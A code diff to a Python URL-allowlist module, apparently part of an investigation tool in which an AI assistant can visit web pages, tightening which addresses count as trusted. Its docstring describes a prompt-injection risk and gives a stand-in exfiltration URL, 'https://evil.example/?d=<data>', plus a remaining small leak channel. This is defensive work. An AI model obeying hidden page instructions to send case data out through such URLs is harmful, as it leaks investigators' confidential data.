@@ -4,8 +4,9 @@ A model that follows an instruction hidden in a page could carry case data out i
 ``https://evil.example/?d=<data>`` reads it. With the case setting ``ai_web`` the investigator accepts
 visits, so the rule only keeps the opening small. An address is allowed when
 
-* the investigator entered it, or a module or page of this case gave it (an entity with a source other than
-  the AI's own input, a link on a page opened since the gateway started);
+* the investigator entered it, or a module or page of this case gave it (``known_without_ai``: what a module
+  made of a long text that the AI itself typed does not count; a link on a page opened since the gateway
+  started does);
 * it is short and plain: see ``plain``.
 
 What this does not stop: a short address carries up to about 240 characters, and the choice between many
@@ -18,6 +19,8 @@ import collections
 import re
 from typing import Any
 from urllib.parse import unquote_plus, urlsplit
+
+from ..core.runtime import known_without_ai
 
 MAX_HOST, MAX_PATH, MAX_QUERY, MAX_LABELS = 60, 100, 80, 5
 MAX_NAME = 64
@@ -78,7 +81,7 @@ class Pages:
         if entity.type == "url" and entity.value in self._links.get(self._case(case), {}):
             return True
         row = case.store.get_entity(entity.id)
-        if row is not None and (row["trust"] == "analyst" or set(row["sources"]) - {"input"}):
+        if row is not None and known_without_ai(row):
             return True
         if entity.type == "url":
             return plain(entity.value)
